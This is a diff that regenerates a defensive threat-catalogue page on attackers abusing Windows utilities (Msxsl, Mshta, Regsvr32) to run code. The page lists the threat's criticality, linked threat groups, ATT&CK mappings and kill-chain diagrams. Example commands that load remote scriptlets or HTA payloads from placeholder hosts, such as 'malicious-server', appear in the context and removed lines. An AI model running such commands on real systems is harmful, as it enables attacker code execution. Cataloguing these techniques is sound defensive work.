@@ -1,17 +1,9 @@
+[Catalogue](../README.md) / [Threat vectors](README.md)
+
 # Malicious Code Execution with Windows Utilities
 
-## Metadata
-| Field | Value |
-| --- | --- |
-| UUID | `d5892ae6-d022-4ac8-858c-c2756067cdac` |
-| Schema | `threat::1.0` |
-| Version | `1` |
-| Created | `2024-11-04` |
-| Modified | `2024-11-04` |
-| TLP | clear (`TLP:CLEAR`) |
-| Organisation | EC DIGIT CSOC (`56b0a0f0-b0bc-47d9-bb46-02f80ae2065a`) |
+*Threat vector · `threat::1.0` · version 1 · modified 2024-11-04 · TLP:CLEAR*
 
-## Description
 ### 1. Msxsl.exe
 
 **Description**: A command-line XSLT processor that can transform XML data using 
@@ -44,64 +36,163 @@ Example:
 regsvr32.exe /s /n /u /i:http://malicious-server/script.sct scrobj.dll
 ```
 
-## Criticality
-**Medium** - A Medium priority incident may affect public health or safety, national security, economic security, foreign relations, civil liberties, or public confidence.
+| Property | Value |
+| --- | --- |
+| Criticality | Medium |
+| Severity | Significant incident |
+| Kill chain | Execution |
+| Surface | Windows, Active Directory, Azure::Compute::Virtual Machines, Windows::Desktop |
+| Actors | [Enterprise] FIN7, FIN7, [Enterprise] Cobalt Group, Cobalt, [Enterprise] APT28, APT28 |
+| ATT&CK | [`T1218.005`](https://attack.mitre.org/techniques/T1218/005) System Binary Proxy Execution: Mshta<br>[`T1218.010`](https://attack.mitre.org/techniques/T1218/010) System Binary Proxy Execution: Regsvr32 |
+| Detection coverage | None |
 
-## Terrain
-Threat Actor must have the ability to execute code on a Windows system where the 
+> [!WARNING]
+> No detection objective addresses this threat vector yet.
+
+**On this page:** [Assessment](#assessment) · [Surface](#surface) · [Actors](#actors) · [ATT&CK techniques](#attck-techniques) · [Chaining](#chaining) · [Metadata](#metadata)
+
+## Assessment
+
+**Criticality: Medium**. A Medium priority incident may affect public health or safety, national security, economic security, foreign relations, civil liberties, or public confidence.
+
+**Terrain:** Threat Actor must have the ability to execute code on a Windows system where the 
 specified utilities Msxsl.exe, Mshta.exe, and Regsvr32.exe are present. 
 This often requires initial access through phishing, exploitation of vulnerabilities, 
 or use of valid credentials.
 
-## Surface
-> **Windows**
-> Microsoft Windows operating systems (all versions)
+**Kill chain** (phase 12 of 18, stage Network Propagation): … Discovery → Privilege Escalation → **Execution** → Credential Access → Lateral Movement …
 
-> **Active Directory**
-> Microsoft Active Directory on-premises directory services
+```mermaid
+flowchart TB
+    accTitle: Kill-chain position
+    accDescr: The threat's own phase, and the phases of the threats chained to it.
+    subgraph lane1["Initial Foothold"]
+        direction LR
+        kc1(["Reconnaissance"])
+        kc2(["Weaponization"])
+        kc3(["Delivery"])
+        kc4(["Social Engineering"])
+        kc5(["Exploitation"])
+        kc6(["Persistence"])
+        kc7(["Defense Evasion"])
+        kc8(["Command & Control"])
+    end
+    subgraph lane2["Network Propagation"]
+        direction LR
+        kc9(["Pivoting"])
+        kc10(["Discovery"])
+        kc11(["Privilege Escalation"])
+        kc12(["Execution<br>this threat"])
+        kc13(["Credential Access"])
+        kc14(["Lateral Movement"])
+    end
+    subgraph lane3["Action on Objectives"]
+        direction LR
+        kc15(["Collection"])
+        kc16(["Exfiltration"])
+        kc17(["Impact"])
+        kc18(["Objectives"])
+    end
+    kc1 --> kc2
+    kc2 --> kc3
+    kc3 --> kc4
+    kc4 --> kc5
+    kc5 --> kc6
+    kc6 --> kc7
+    kc7 --> kc8
+    kc9 --> kc10
+    kc10 --> kc11
+    kc11 --> kc12
+    kc12 --> kc13
+    kc13 --> kc14
+    kc15 --> kc16
+    kc16 --> kc17
+    kc17 --> kc18
+    lane1 --> lane2 --> lane3
+    classDef phase fill:#f9fafb,stroke:#d0d5dd,color:#475467
+    classDef focus stroke-width:3px
+    class kc1,kc2,kc3,kc4,kc5,kc6,kc7,kc8,kc9,kc10,kc11,kc12,kc13,kc14,kc15,kc16,kc17,kc18 phase
+    class kc12 focus
+    classDef current fill:#eff8ff,stroke:#1570ef,color:#102a56,stroke-width:3px
+    class kc12 current
+    style lane1 fill:transparent,stroke:#98a2b3,stroke-dasharray:4 4
+    style lane2 fill:transparent,stroke:#98a2b3,stroke-dasharray:4 4
+    style lane3 fill:transparent,stroke:#98a2b3,stroke-dasharray:4 4
+```
 
-> **Azure::Compute::Virtual Machines**
-> Azure Virtual Machines
+*Shapes:* stadium = kill-chain phase; bold outline = this page. *Colours:* blue = this threat vector.
 
-> **Windows::Desktop**
-> Microsoft Windows desktop editions
-
-## Threat Assessment
 | Dimension | Assessment | Description |
 | --- | --- | --- |
 | Severity | Significant incident | A cyber attack which has a serious impact on a large organisation or on wider / local government, or which poses a considerable risk to central government or (inter)national essential services. |
 | Impact | Data Breach<br>Business disruption<br>Reputational Damages<br>Legal and regulatory | Non-public information has been accessed from the outside, and successfully extracted.<br>Business disruption<br>Damages to the organization public view may be achieved by using directly the access gained, or indirectly with data gathered.<br>Legal and regulatory costs |
 | Leverage | Elevation of privilege<br>Tampering<br>Spoofing | Capacity to augment leverage over the target system by upgrading the compromised access rights<br>Threat action intending to maliciously change or modify persistent data, such as records in a database, and the alteration of data in transit between two computers over an open network, such as the Internet.<br>Threat action aimed at accessing and use of another user’s credentials, such as username and password. |
 | Viability | Likely | Probable (probably) - 55-80% |
-| Kill Chain | Execution | Techniques that result in execution of attacker-controlled code on a local or remote system. |
+| Kill chain | Execution | Techniques that result in execution of attacker-controlled code on a local or remote system. |
+
+## Surface
+
+| Surface | Description |
+| --- | --- |
+| Windows | Microsoft Windows operating systems (all versions) |
+| Active Directory | Microsoft Active Directory on-premises directory services |
+| Azure::Compute::Virtual Machines | Azure Virtual Machines |
+| Windows::Desktop | Microsoft Windows desktop editions |
 
 ## Actors
+
 | Actor | ID | Source | Description |
 | --- | --- | --- | --- |
-| [[Enterprise] FIN7](https://attack.mitre.org/groups/G0046) | `att&ck::G0046` | att&ck | [FIN7](https://attack.mitre.org/groups/G0046) is a financially-motivated threat group that has been active since 2013. [FIN7](https://attack.mitre.org/groups/G0046) has targeted the retail, restaurant, hospitality, software, consulting, financial services, medical equipment, cloud services, media, food and beverage, transportation, pharmaceutical, and utilities industries in the United States. A portion of [FIN7](https://attack.mitre.org/groups/G0046) was operated out of a front company called Combi Security and often used point-of-sale malware for targeting efforts. Since 2020, [FIN7](https://attack.mitre.org/groups/G0046) shifted operations to big game hunting (BGH), including use of [REvil](https://attack.mitre.org/software/S0496) ransomware and their own Ransomware-as-a-Service (RaaS), Darkside. FIN7 may be linked to the [Carbanak](https://attack.mitre.org/groups/G0008) Group, but multiple threat groups have been observed using [Carbanak](https://attack.mitre.org/software/S0030), leading these groups to be tracked separately.(Citation: FireEye FIN7 March 2017)(Citation: FireEye FIN7 April 2017)(Citation: FireEye CARBANAK June 2017)(Citation: FireEye FIN7 Aug 2018)(Citation: CrowdStrike Carbon Spider August 2021)(Citation: Mandiant FIN7 Apr 2022)(Citation: BiZone Lizar May 2021) |
+| [[Enterprise] FIN7](https://attack.mitre.org/groups/G0046)<br>*also GOLD NIAGARA, ITG14, Carbon Spider, ELBRUS and 1 more* | `att&ck::G0046` | att&ck | [FIN7](https://attack.mitre.org/groups/G0046) is a financially-motivated threat group that has been active since 2013. |
 | FIN7 | `misp::00220228-a5a4-4032-a30d-826bb55aa3fb` | misp | Groups targeting financial organizations or people with significant financial assets. |
-| [[Enterprise] Cobalt Group](https://attack.mitre.org/groups/G0080) | `att&ck::G0080` | att&ck | [Cobalt Group](https://attack.mitre.org/groups/G0080) is a financially motivated threat group that has primarily targeted financial institutions since at least 2016. The group has conducted intrusions to steal money via targeting ATM systems, card processing, payment systems and SWIFT systems. [Cobalt Group](https://attack.mitre.org/groups/G0080) has mainly targeted banks in Eastern Europe, Central Asia, and Southeast Asia. One of the alleged leaders was arrested in Spain in early 2018, but the group still appears to be active. The group has been known to target organizations in order to use their access to then compromise additional victims.(Citation: Talos Cobalt Group July 2018)(Citation: PTSecurity Cobalt Group Aug 2017)(Citation: PTSecurity Cobalt Dec 2016)(Citation: Group IB Cobalt Aug 2017)(Citation: Proofpoint Cobalt June 2017)(Citation: RiskIQ Cobalt Nov 2017)(Citation: RiskIQ Cobalt Jan 2018) Reporting indicates there may be links between [Cobalt Group](https://attack.mitre.org/groups/G0080) and both the malware [Carbanak](https://attack.mitre.org/software/S0030) and the group [Carbanak](https://attack.mitre.org/groups/G0008).(Citation: Europol Cobalt Mar 2018) |
-| Cobalt | `misp::01967480-c49b-4d4a-a7fa-aef0eaf535fe` | misp | A criminal group dubbed Cobalt is behind synchronized ATM heists that saw machines across Europe, CIS countries (including Russia), and Malaysia being raided simultaneously, in the span of a few hours. The group has been active since June 2016, and their latest attacks happened in July and August. |
-| [[Enterprise] APT28](https://attack.mitre.org/groups/G0007) | `att&ck::G0007` | att&ck | [APT28](https://attack.mitre.org/groups/G0007) is a threat group that has been attributed to Russia's General Staff Main Intelligence Directorate (GRU) 85th Main Special Service Center (GTsSS) military unit 26165.(Citation: NSA/FBI Drovorub August 2020)(Citation: Cybersecurity Advisory GRU Brute Force Campaign July 2021) This group has been active since at least 2004.(Citation: DOJ GRU Indictment Jul 2018)(Citation: Ars Technica GRU indictment Jul 2018)(Citation: Crowdstrike DNC June 2016)(Citation: FireEye APT28)(Citation: SecureWorks TG-4127)(Citation: FireEye APT28 January 2017)(Citation: GRIZZLY STEPPE JAR)(Citation: Sofacy DealersChoice)(Citation: Palo Alto Sofacy 06-2018)(Citation: Symantec APT28 Oct 2018)(Citation: ESET Zebrocy May 2019)  [APT28](https://attack.mitre.org/groups/G0007) reportedly compromised the Hillary Clinton campaign, the Democratic National Committee, and the Democratic Congressional Campaign Committee in 2016 in an attempt to interfere with the U.S. presidential election.(Citation: Crowdstrike DNC June 2016) In 2018, the US indicted five GRU Unit 26165 officers associated with [APT28](https://attack.mitre.org/groups/G0007) for cyber operations (including close-access operations) conducted between 2014 and 2018 against the World Anti-Doping Agency (WADA), the US Anti-Doping Agency, a US nuclear facility, the Organization for the Prohibition of Chemical Weapons (OPCW), the Spiez Swiss Chemicals Laboratory, and other organizations.(Citation: US District Court Indictment GRU Oct 2018) Some of these were conducted with the assistance of GRU Unit 74455, which is also referred to as [Sandworm Team](https://attack.mitre.org/groups/G0034). |
-| APT28 | `misp::5b4ee3ea-eee3-4c8e-8323-85ae32658754` | misp | The Sofacy Group (also known as APT28, Pawn Storm, Fancy Bear and Sednit) is a cyber espionage group believed to have ties to the Russian government. Likely operating since 2007, the group is known to target government, military, and security organizations. It has been characterized as an advanced persistent threat. |
+| [[Enterprise] Cobalt Group](https://attack.mitre.org/groups/G0080)<br>*also GOLD KINGSWOOD, Cobalt Gang, Cobalt Spider* | `att&ck::G0080` | att&ck | [Cobalt Group](https://attack.mitre.org/groups/G0080) is a financially motivated threat group that has primarily targeted financial institutions since at least 2016. |
+| Cobalt | `misp::01967480-c49b-4d4a-a7fa-aef0eaf535fe` | misp | A criminal group dubbed Cobalt is behind synchronized ATM heists that saw machines across Europe, CIS countries (including Russia), and Malaysia being raided simultaneously, in the span of a few hours. |
+| [[Enterprise] APT28](https://attack.mitre.org/groups/G0007)<br>*also IRON TWILIGHT, SNAKEMACKEREL, Swallowtail, Group 74 and 11 more* | `att&ck::G0007` | att&ck | [APT28](https://attack.mitre.org/groups/G0007) is a threat group that has been attributed to Russia's General Staff Main Intelligence Directorate (GRU) 85th Main Special Service Center (GTsSS) military unit 26165. |
+| APT28 | `misp::5b4ee3ea-eee3-4c8e-8323-85ae32658754` | misp | The Sofacy Group (also known as APT28, Pawn Storm, Fancy Bear and Sednit) is a cyber espionage group believed to have ties to the Russian government. |
 
-## ATT&CK Techniques
-| Technique | Name | Description |
-| --- | --- | --- |
-| `T1218.005` | [System Binary Proxy Execution: Mshta](https://attack.mitre.org/techniques/T1218/005) | Adversaries may abuse mshta.exe to proxy execution of malicious .hta files and Javascript or VBScript through a trusted Windows utility. There are several examples of different types of threats leveraging mshta.exe during initial compromise and for execution of code (Citation: Cylance Dust Storm) (Citation: Red Canary HTA Abuse Part Deux) (Citation: FireEye Attacks Leveraging HTA) (Citation: Airbus Security Kovter Analysis) (Citation: FireEye FIN7 April 2017)   Mshta.exe is a utility that executes Microsoft HTML Applications (HTA) files. (Citation: Wikipedia HTML Application) HTAs are standalone applications that execute using the same models and technologies of Internet Explorer, but outside of the browser. (Citation: MSDN HTML Applications)  Files may be executed by mshta.exe through an inline script: <code>mshta vbscript:Close(Execute("GetObject(""script:https[:]//webserver/payload[.]sct"")"))</code>  They may also be executed directly from URLs: <code>mshta http[:]//webserver/payload[.]hta</code>  Mshta.exe can be used to bypass application control solutions that do not account for its potential use. Since mshta.exe executes outside of the Internet Explorer's security context, it also bypasses browser security settings. (Citation: LOLBAS Mshta) |
-| `T1218.010` | [System Binary Proxy Execution: Regsvr32](https://attack.mitre.org/techniques/T1218/010) | Adversaries may abuse Regsvr32.exe to proxy execution of malicious code. Regsvr32.exe is a command-line program used to register and unregister object linking and embedding controls, including dynamic link libraries (DLLs), on Windows systems. The Regsvr32.exe binary may also be signed by Microsoft. (Citation: Microsoft Regsvr32)  Malicious usage of Regsvr32.exe may avoid triggering security tools that may not monitor execution of, and modules loaded by, the regsvr32.exe process because of allowlists or false positives from Windows using regsvr32.exe for normal operations. Regsvr32.exe can also be used to specifically bypass application control using functionality to load COM scriptlets to execute DLLs under user permissions. Since Regsvr32.exe is network and proxy aware, the scripts can be loaded by passing a uniform resource locator (URL) to file on an external Web server as an argument during invocation. This method makes no changes to the Registry as the COM object is not actually registered, only executed. (Citation: LOLBAS Regsvr32) This variation of the technique is often referred to as a "Squiblydoo" and has been used in campaigns targeting governments. (Citation: Carbon Black Squiblydoo Apr 2016) (Citation: FireEye Regsvr32 Targeting Mongolian Gov)  Regsvr32.exe can also be leveraged to register a COM Object used to establish persistence via [Component Object Model Hijacking](https://attack.mitre.org/techniques/T1546/015). (Citation: Carbon Black Squiblydoo Apr 2016) |
+## ATT&CK techniques
+
+| Technique | Name | Tactics | Detected by | Summary |
+| --- | --- | --- | --- | --- |
+| [`T1218.005`](https://attack.mitre.org/techniques/T1218/005) | System Binary Proxy Execution: Mshta | Stealth | *No rule* | Adversaries may abuse mshta.exe to proxy execution of malicious .hta files and Javascript or VBScript through a trusted Windows utility. |
+| [`T1218.010`](https://attack.mitre.org/techniques/T1218/010) | System Binary Proxy Execution: Regsvr32 | Stealth | *No rule* | Adversaries may abuse Regsvr32.exe to proxy execution of malicious code. |
 
 ## Chaining
+
 ```mermaid
 flowchart LR
-subgraph "Execution"
-d5892ae6_d022_4ac8_858c_c2756067cdac{{"Malicious Code Execution<br>with Windows Utilities"}}
-d5039f2c_9fcc_4ba3_ad6a_da8c891ba745{{"Abuse of Windows<br>Utilities"}}
-end
-d5892ae6_d022_4ac8_858c_c2756067cdac -->|implements| d5039f2c_9fcc_4ba3_ad6a_da8c891ba745
+    accTitle: Threat chaining of Malicious Code Execution with Windows Utilities
+    accDescr: Threat vectors linked by chaining relations, grouped by kill-chain phase.
+    subgraph lane1["Execution"]
+        thr1{{"Malicious Code Execution<br>with Windows Utilities"}}
+        thr2{{"Abuse of Windows Utilities"}}
+    end
+    thr2 ==>|"implemented"| thr1
+    classDef threat fill:#fdecea,stroke:#b42318,color:#3d0c09
+    classDef focus stroke-width:3px
+    class thr1,thr2 threat
+    class thr1 focus
+    style lane1 fill:transparent,stroke:#98a2b3,stroke-dasharray:4 4
 ```
-### Chaining details
-#### implements -> [Abuse of Windows Utilities](abuse-of-windows-utilities.md) (`d5039f2c-9fcc-4ba3-ad6a-da8c891ba745`) (`atomicity::implements`)
-This TVM is implementing the bigger TVM : Abuse of Windows Utilities
 
-- **Target UUID**: `d5039f2c-9fcc-4ba3-ad6a-da8c891ba745`
+*Shapes:* hexagon = threat vector; bold outline = this page. *Lines:* thick line = composition.
+
+### Chaining relations
+
+| Relation | Threat vector | Family | Meaning |
+| --- | --- | --- | --- |
+| `implements` | [Abuse of Windows Utilities](abuse-of-windows-utilities.md) | atomicity | This TVM is implementing the bigger TVM : Abuse of Windows Utilities |
+
+## Metadata
+
+| Field | Value |
+| --- | --- |
+| UUID | `d5892ae6-d022-4ac8-858c-c2756067cdac` |
+| Schema | `threat::1.0` |
+| Version | `1` |
+| Created | `2024-11-04` |
+| Modified | `2024-11-04` |
+| TLP | clear (`TLP:CLEAR`) |
+| Organisation | EC DIGIT CSOC (`56b0a0f0-b0bc-47d9-bb46-02f80ae2065a`) |
+
+<!-- Generated by opentide (opentide generate docs). Edit the object's YAML instead: this page is rewritten on every run. -->
